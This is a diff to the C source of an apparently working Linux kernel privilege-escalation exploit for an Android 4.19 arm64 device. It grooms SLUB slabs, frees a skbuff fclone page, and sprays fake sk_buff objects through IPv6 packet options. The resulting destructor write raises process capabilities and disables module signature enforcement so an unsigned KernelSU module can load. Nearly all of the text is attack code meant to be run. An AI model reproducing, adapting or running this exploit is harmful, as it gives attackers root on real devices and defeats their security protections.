@@ -807,22 +807,35 @@ static int drain_guards_range(unsigned first, unsigned end, int reverse) {
 }
 
 static void reclaim_reserved_guards(const int rc[4]) {
+    /* Drain each reservation on the CPU that allocated it (muling0721 4.19
+     * stage).  Remote frees would park the target slab on another CPU's
+     * partial list; draining in place lets SLUB push the target slab to
+     * node->partial and free it to buddy. */
     for (unsigned i = 0; i < FULL_RECLAIM_CPU_COUNT; i++) {
         unsigned first_guard = FULL_PRE_GUARD_COUNT - (i + 1U) * FULL_RECLAIM_GUARDS_PER_CPU;
         unsigned end_guard = first_guard + FULL_RECLAIM_GUARDS_PER_CPU;
-        unsigned remote_first = end_guard - FULL_REMOTE_KICK_GUARDS_PER_CPU;
-        unsigned donor = (i + 1U) % FULL_RECLAIM_CPU_COUNT;
-        pin_cpu(rc[donor]);
-        drain_guards_range(remote_first, end_guard, 1);
-    }
-    usleep(FULL_DEFER_SETTLE_US);
-    for (unsigned i = 0; i < FULL_RECLAIM_CPU_COUNT; i++) {
-        unsigned first_guard = FULL_PRE_GUARD_COUNT - (i + 1U) * FULL_RECLAIM_GUARDS_PER_CPU;
-        unsigned end_guard = first_guard + FULL_RECLAIM_GUARDS_PER_CPU;
-        unsigned local_end = first_guard + FULL_LOCAL_TAIL_GUARDS_PER_CPU;
         pin_cpu(rc[i]);
-        drain_guards_range(first_guard, local_end, 1);
+        drain_guards_range(first_guard, end_guard, 1);
     }
+}
+
+/* Empty the order-2 skbuff_fclone_cache slab holding the stale skb2 and
+ * force SLUB to return it to buddy.  14 full guard slabs push the frozen
+ * per-CPU partial list (cpu_partial=13 for size-512) to node->partial, then
+ * the target slab's <=32 post guards are drained in reverse so the page is
+ * freed at the very last recv, just before the fake kmalloc-512 spray.  All
+ * later post guards stay allocated so no other order-2 page gets in front of
+ * the target page on the buddy freelist. */
+static int release_target_fclone_slab(void) {
+    for (unsigned i = 0; i < 14U; i++) {
+        unsigned index = FULL_PRE_GUARD_COUNT + 96U + 32U * i;
+        if (index >= FULL_GUARD_COUNT) break;
+        if (drain_one_guard(index)) return -1;
+    }
+    for (unsigned i = 32U; i > 0U; i--) {
+        if (drain_one_guard(FULL_PRE_GUARD_COUNT + i - 1U)) return -1;
+    }
+    return 0;
 }
 
 static void cleanup_guards_abortive(int pairs_made) {
@@ -908,6 +921,156 @@ static int spray_pages(void) {
             }
             sent++;
         }
+    }
+    return sent;
+}
+
+/* ============ kmalloc-512 fake-skb option spray (4.19 arm64) ============
+ * Ported from the verified muling0721 4.19 stage.  Each AF_INET6 UDP socket
+ * gets a 504-byte ipv6_txoptions object via IPV6_2292PKTOPTIONS (option 6)
+ * from a 440-byte cmsg buffer; that buffer is copied to object offset 64, so
+ * the fake sk_buff sits at object offset 248 (message offset 184) ==
+ * sk_buff_fclones.skb2.  kmalloc-512 has the same order-2 slab geometry as
+ * skbuff_fclone_cache on CPH2333 (32 objects, 4 pages), so a freshly
+ * allocated kmalloc-512 slab takes the just-released fclone page and lands
+ * the fake sk_buff exactly on the stale skb2 pointer.  Destructor
+ * sock_rmem_free(T - 0x108) then subtracts `amount` from *(u32 *)T. */
+#define OPT_SPRAY_MAX 15500
+#define OPT_MSG_LEN   440
+#define OPT_FAKE_OFF  184
+#define OPT_IPV6_2292PKTOPTIONS 6
+#define FILLER_MAX_RX 48
+#define FILLER_MAX_PACKETS 768
+#define FILLER_PACKET_SIZE 80
+#define FILLER_SKB_TRUESIZE 768U
+
+static int g_opt_fd[OPT_SPRAY_MAX];
+static int g_opt_made = 0;
+static unsigned char g_opt_msg[OPT_MSG_LEN];
+static int g_filler_rx[FILLER_MAX_RX];
+static int g_filler_rx_made = 0;
+static int g_filler_tx = -1;
+static unsigned int g_filler_queued = 0;
+
+static void opt_put_u32(unsigned char *d, size_t off, uint32_t v) {
+    if (off + 4 <= OPT_MSG_LEN) memcpy(d + off, &v, 4);
+}
+static void opt_put_u64(unsigned char *d, size_t off, uint64_t v) {
+    if (off + 8 <= OPT_MSG_LEN) memcpy(d + off, &v, 8);
+}
+static void build_opt_msg(uint64_t T, uint32_t amount) {
+    const size_t fake = OPT_FAKE_OFF;
+    uint64_t sk = T - SOCK_RMEM_ALLOC_OFF;
+    uint64_t destr = g_ktext + OFF_SOCK_RMEM_FREE;
+    memset(g_opt_msg, 0, OPT_MSG_LEN);
+    /* cmsghdr + one obsolete type-2 IPv6 routing header */
+    opt_put_u64(g_opt_msg, 0, (uint64_t)OPT_MSG_LEN);
+    opt_put_u32(g_opt_msg, 8, 41 /* IPPROTO_IPV6 */);
+    opt_put_u32(g_opt_msg, 12, 5 /* IPV6_2292RTHDR */);
+    g_opt_msg[16] = 0; g_opt_msg[17] = 2; g_opt_msg[18] = 2; g_opt_msg[19] = 1;
+    /* fake sk_buff: rbnode={3,0,0}, sk, destructor, truesize, fclone/refs */
+    opt_put_u64(g_opt_msg, fake + 0, 3ULL);
+    opt_put_u64(g_opt_msg, fake + 24, sk);
+    opt_put_u64(g_opt_msg, fake + 96, destr);
+    opt_put_u32(g_opt_msg, fake + 240, amount);
+    g_opt_msg[fake + 142] = 8U;
+    opt_put_u32(g_opt_msg, fake + 244, 1U);
+    opt_put_u32(g_opt_msg, fake + 248, 2U);
+}
+static int count_open_fds(void) {
+    DIR *d = opendir("/proc/self/fd");
+    if (!d) return 0;
+    int n = 0;
+    struct dirent *de;
+    while ((de = readdir(d)) != NULL) {
+        if (de->d_name[0] == '.') continue;
+        n++;
+    }
+    closedir(d);
+    return n;
+}
+static void opt_spray_prepare(void) {
+    if (g_opt_made > 0) return;
+    int open = count_open_fds();
+    int want = 31000 - open - 4000; /* leave room for the next stages' guards */
+    if (want > OPT_SPRAY_MAX) want = OPT_SPRAY_MAX;
+    if (want < 2000) want = 2000;
+    for (int i = 0; i < want; i++) {
+        int fd = socket(AF_INET6, SOCK_DGRAM | SOCK_CLOEXEC, 0);
+        if (fd < 0) break;
+        g_opt_fd[i] = fd;
+        g_opt_made++;
+    }
+    logmsg("[opt] prepared %d AF_INET6 option-spray sockets (open_fds=%d)", g_opt_made, open);
+}
+static void opt_spray_cleanup(void) {
+    for (int i = 0; i < g_opt_made; i++) {
+        if (g_opt_fd[i] >= 0) close(g_opt_fd[i]);
+        g_opt_fd[i] = -1;
+    }
+    g_opt_made = 0;
+    for (int i = 0; i < g_filler_rx_made; i++) {
+        if (g_filler_rx[i] >= 0) close(g_filler_rx[i]);
+        g_filler_rx[i] = -1;
+    }
+    g_filler_rx_made = 0;
+    if (g_filler_tx >= 0) { close(g_filler_tx); g_filler_tx = -1; }
+    g_filler_queued = 0;
+}
+static int prefill_kmalloc512(void) {
+    unsigned char payload[FILLER_PACKET_SIZE];
+    memset(payload, 'F', sizeof(payload));
+    if (g_filler_tx < 0) g_filler_tx = socket(AF_INET, SOCK_DGRAM | SOCK_CLOEXEC, 0);
+    if (g_filler_tx < 0) return -1;
+    for (int i = 0; i < FILLER_MAX_RX; i++) {
+        int rx = socket(AF_INET, SOCK_DGRAM | SOCK_CLOEXEC, 0);
+        if (rx < 0) break;
+        g_filler_rx[g_filler_rx_made++] = rx;
+        int large = 1 << 20;
+        setsockopt(rx, SOL_SOCKET, SO_RCVBUF, &large, sizeof(large));
+        int actual = 0; socklen_t ol = sizeof(actual);
+        if (getsockopt(rx, SOL_SOCKET, SO_RCVBUF, &actual, &ol) != 0 || actual <= 0) actual = 212992;
+        struct sockaddr_in a;
+        memset(&a, 0, sizeof(a));
+        a.sin_family = AF_INET;
+        a.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+        a.sin_port = 0;
+        if (bind(rx, (struct sockaddr *)&a, sizeof(a)) != 0) break;
+        socklen_t al = sizeof(a);
+        if (getsockname(rx, (struct sockaddr *)&a, &al) != 0) break;
+        unsigned queued = (unsigned)actual / FILLER_SKB_TRUESIZE;
+        if (queued > FILLER_MAX_PACKETS) queued = FILLER_MAX_PACKETS;
+        unsigned packets = queued + 24U;
+        while (packets-- != 0U) {
+            ssize_t s = sendto(g_filler_tx, payload, sizeof(payload), MSG_DONTWAIT | MSG_NOSIGNAL,
+                               (struct sockaddr *)&a, sizeof(a));
+            if (s < 0 && (errno == EINTR || errno == EAGAIN || errno == ENOBUFS)) continue;
+            if (s != (ssize_t)sizeof(payload)) break;
+        }
+        g_filler_queued += queued;
+    }
+    logmsg("[opt] prefill kmalloc-512 filler_queued=%u rx=%d", g_filler_queued, g_filler_rx_made);
+    return g_filler_queued > 0 ? 0 : -1;
+}
+static int spray_opt_batch(unsigned first, unsigned count) {
+    for (unsigned i = 0; i < count; i++) {
+        if (setsockopt(g_opt_fd[first + i], IPPROTO_IPV6, OPT_IPV6_2292PKTOPTIONS,
+                       g_opt_msg, sizeof(g_opt_msg)) != 0)
+            return errno;
+    }
+    return 0;
+}
+static int spray_opt_all(const int rc[4]) {
+    unsigned per = (unsigned)g_opt_made / 4U;
+    int sent = 0;
+    for (int i = 0; i < 4; i++) {
+        unsigned first = (unsigned)i * per;
+        unsigned count = (i == 3) ? (unsigned)g_opt_made - first : per;
+        if (!count) continue;
+        pin_cpu(rc[i]);
+        int er = spray_opt_batch(first, count);
+        if (er) { logmsg("[opt] spray fail batch=%d errno=%d", i, er); break; }
+        sent += (int)count;
     }
     return sent;
 }
@@ -1270,20 +1433,19 @@ static int one_write_attempt(uint64_t T, uint32_t amount, struct sock_filter *pr
         pin_cpu(q_cpu);
         arm_guards_range(FULL_PRE_GUARD_COUNT, FULL_GUARD_COUNT);
         drain_guards_range(0, FULL_FIRST_DRAIN_COUNT, 0);
+        prefill_kmalloc512();
 
         struct linger ab = { 1, 0 };
         setsockopt(rr.q_fd, SOL_SOCKET, SO_LINGER, &ab, sizeof(ab));
         close(rr.q_fd); rr.q_fd = -1;
 
-        drain_guards_range(FULL_PRE_GUARD_COUNT, FULL_GUARD_COUNT, 1);
         reclaim_reserved_guards(rc);
-
         pin_cpu(q_cpu);
-        set_fake(T, amount);
-        int sent = spray_pages();
+        int rls = release_target_fclone_slab();
+        int sent = spray_opt_all(rc);
         struct sockaddr unspec = { .sa_family = AF_UNSPEC };
         int pr = connect(rr.victim_fd, &unspec, sizeof(unspec));
-        logmsg("[%s] PURGE DONE pr=%d dg=%d", tag, pr, sent);
+        logmsg("[%s] PURGE DONE pr=%d opt=%d release=%d", tag, pr, sent, rls);
 
         keep_fd(rr.victim_fd);
         if (rr.old_fd >= 0) keep_fd(rr.old_fd);
@@ -1313,13 +1475,25 @@ typedef int (*check_fn)(void);
 static int run_until_one_rootgate(uint64_t T, uint32_t amount, check_fn ok, const char *name,
                                   int max_attempts, struct sock_filter *prog) {
     if (ok()) { logmsg("[+] '%s' already OK before start", name); return 1; }
+    build_opt_msg(T, amount);
+    opt_spray_prepare();
     for (int i = 0; i < max_attempts; i++) {
         int r = one_write_attempt(T, amount, prog, name);
         if (r == 2) {
-            logmsg("[*] '%s' first root_gate purge done at i=%d; target check now=%d", name, i, ok());
+            int now = ok();
+            logmsg("[*] '%s' first root_gate purge done at i=%d; target check now=%d", name, i, now);
+            if (!now) {
+                logmsg("[-] '%s' write missed after root_gate; parking without retry", name);
+                park_forever("root_gate write missed");
+            }
+            opt_spray_cleanup();
             return 2;
         }
-        if (ok()) { logmsg("[+] '%s' became OK without root_gate at i=%d", name, i); return 1; }
+        if (ok()) {
+            logmsg("[+] '%s' became OK without root_gate at i=%d", name, i);
+            opt_spray_cleanup();
+            return 1;
+        }
     }
     logmsg("[-] '%s' no root_gate after %d attempts", name, max_attempts);
     return 0;
@@ -2316,7 +2490,7 @@ int main(int argc, char **argv) {
         return 0;
     }
 
-    prep_spray_sockets();
+    /* write spray is the per-stage kmalloc-512 option spray */
 
     if (!strcmp(mode, "perm")) {
         char mb[160];
@@ -2479,16 +2653,22 @@ int main(int argc, char **argv) {
         logmsg("[cph] CapEff now=%#llx ok=%d", read_status_cap("CapEff"), check_cap_eff_full());
         if (!check_cap_eff_full()) park_forever("cph cap_eff failed");
 
-        /* 4) cred->cap_bset low -> 0xffffffff (executed as uid 0 -> full permitted/effective) */
-        for (int r = 0; r < 4 && !check_cap_bnd_full(); r++) {
-            uint32_t oldv = (uint32_t)read_status_cap("CapBnd");
-            uint32_t amt = oldv + 1U;
-            logmsg("[cph] cap_bnd round %d old=%#x amt=%#x", r, oldv, amt);
-            run_until_one_rootgate(cred + 0x40, amt, check_cap_bnd_full, "cap_bnd", max_att, prog);
-            sync(); sync(); drain_spray_sockets();
+        /* 4) cred->cap_bset is not needed in app mode: we keep the app uid
+         *    (no setresuid) and capability checks only consult cap_effective,
+         *    which is already fully raised above. */
+        if (!g_app_mode) {
+            for (int r = 0; r < 4 && !check_cap_bnd_full(); r++) {
+                uint32_t oldv = (uint32_t)read_status_cap("CapBnd");
+                uint32_t amt = oldv + 1U;
+                logmsg("[cph] cap_bnd round %d old=%#x amt=%#x", r, oldv, amt);
+                run_until_one_rootgate(cred + 0x40, amt, check_cap_bnd_full, "cap_bnd", max_att, prog);
+                sync(); sync(); drain_spray_sockets();
+            }
+            logmsg("[cph] CapBnd now=%#llx ok=%d", read_status_cap("CapBnd"), check_cap_bnd_full());
+            if (!check_cap_bnd_full()) park_forever("cph cap_bnd failed");
+        } else {
+            logmsg("[cph] app mode: cap_bnd rootgate skipped (effective caps already full)");
         }
-        logmsg("[cph] CapBnd now=%#llx ok=%d", read_status_cap("CapBnd"), check_cap_bnd_full());
-        if (!check_cap_bnd_full()) park_forever("cph cap_bnd failed");
 
         /* 4b) sig_enforce -> 0 (4th and last rootgate) so an unsigned 4.19
          *     KernelSU LKM can be loaded. */
